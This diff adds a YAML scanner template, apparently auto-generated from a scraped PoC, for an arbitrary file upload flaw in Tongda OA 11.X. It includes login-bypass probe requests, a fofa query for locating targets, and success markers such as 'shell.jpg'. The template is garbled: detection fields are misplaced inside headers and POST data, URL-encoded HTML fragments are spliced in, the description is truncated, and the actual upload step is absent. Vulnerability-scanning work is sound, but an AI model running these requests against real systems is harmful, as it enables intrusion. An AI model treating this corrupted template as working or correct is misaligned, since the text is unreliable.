@@ -1,0 +1,118 @@
+Id:
+VulnIde: 'vuln-Tss-6478'
+Name: '通达 11.X upload.php 任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '//general/login_code.php'
+    Headers: |-
+      User-Agent: Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0; Acoo Browser; SLCC1; .NET CLR 2.0.50727; Media Center PC 5.0; .NET CLR 3.0.04506)
+      Accept: */*
+    PostData: |-
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '//logincheck_code.php'
+    Headers: |-
+      User-Agent: Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0; Acoo Browser; SLCC1; .NET CLR 2.0.50727; Media Center PC 5.0; .NET CLR 3.0.04506)
+      Accept: */*
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      CODEUID=%7B§codeuid§%7D&UID=1
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/_Sec.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:104.0) Gecko/20100101 Firefox/104.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      DNT: 1
+      redirects: true
+      extractors: 
+    PostData: |-
+      - type: regex
+      name: codeuid
+      part: body
+      internal: true
+      regex:
+      - "[0-9A-Z-]{36}"
+      - type: regex
+      name: phpsessid
+      part: header
+      internal: true
+      regex:
+      - "[0-9a-z]{26}"
+      matchers-condition: and
+      matchers:
+      - type: word
+      words:
+      - "SecExplorer666"
+      - type: dsl
+      dsl:
+      - "len(body)<20"%3C/pre%3E%3Cp data-lake-id="ua1bf5c9d" id="ua1bf5c9d"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240716/1721101042875596.png" title="通达 11.X upload.php 任意文件上传漏洞" alt="1717416886022-7852dd15-3e79-48ee-8de5-1c69af9d061f.png"%3E%3C/img%3E
+      %3C/p%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】通达 11.X upload.php 任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="SHcZY" id="SHcZY"%3E%3Cspan data-lake-id="u0cf798b2" id="u0cf798b2" style="color: rgb(51, 51, 51)"%3E0x01 漏洞描述%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u30f4510f" id="u30f4510f"%3E%3Cspan data-lake-id="u1e3173f7" id="u1e3173f7" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通达OA是由北京通达信科科技有限公司自主研发的协同办公自动化系统，包括流程审批、行政办公、日常事务、数据统计分析、即时通讯、移动办公等，后台/general/data_center/utils/upload.php存在任意文件上传漏洞，用户可以通过上传任意文件到服务器中，并且可以借助上传的文件利用shell工具直接获得system权限。%3C/span%3E%3C/p%3E%3Ch3 data-lake-id="oi7Nn" id="oi7Nn"%3E%3Cspan data-lake-id="u76a6429e" id="u76a6429e" style="color: rgb(51, 51, 51)"%3E0x02 漏洞环境%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u0d656572" id="u0d656572"%3E%3Cspan data-lake-id="u4b0a9b5e" id="u4b0a9b5e" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3Efofa：app="TDXK-通达OA"%3C/span%3E%3C/p%3E%3Cp data-lake-id="ue4ec3fd9" id="ue4ec3fd9"%3E
+  %3Cimg src="/ueditor/php/upload/image/20240716/1721101041887784.png" title="通达 11.X upload.php 任意文件上传漏洞" alt="17
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-14482）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=114482
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达 11.X upload.php 任意文件上传漏洞
+    Description: |
+      【语料描述】通达 11.X upload.php 任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="SHcZY" id="SHcZY"%3E%3Cspan data-lake-id="u0cf798b2" id="u0cf798b2" style="color: rgb(51, 51, 51)"%3E0x01 漏洞描述%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u30f4510f" id="u30f4510f"%3E%3Cspan data-lake-id="u1e3173f7" id="u1e3173f7" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3E通达OA是由北京通达信科科技有限公司自主研发的协同办公自动化系统，包括流程审批、行政办公、日常事务、数据统计分析、即时通讯、移动办公等，后台/general/data_center/utils/upload.php存在任意文件上传漏洞，用户可以通过上传任意文件到服务器中，并且可以借助上传的文件利用shell工具直接获得system权限。%3C/span%3E%3C/p%3E%3Ch3 data-lake-id="oi7Nn" id="oi7Nn"%3E%3Cspan data-lake-id="u76a6429e" id="u76a6429e" style="color: rgb(51, 51, 51)"%3E0x02 漏洞环境%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u0d656572" id="u0d656572"%3E%3Cspan data-lake-id="u4b0a9b5e" id="u4b0a9b5e" class="lake-fontsize-12" style="color: rgb(77, 77, 77)"%3Efofa：app="TDXK-通达OA"%3C/span%3E%3C/p%3E%3Cp data-lake-id="ue4ec3fd9" id="ue4ec3fd9"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240716/1721101041887784.png" title="通达 11.X upload.php 任意文件上传漏洞" alt="17
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-14482）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-14482)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-14482). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
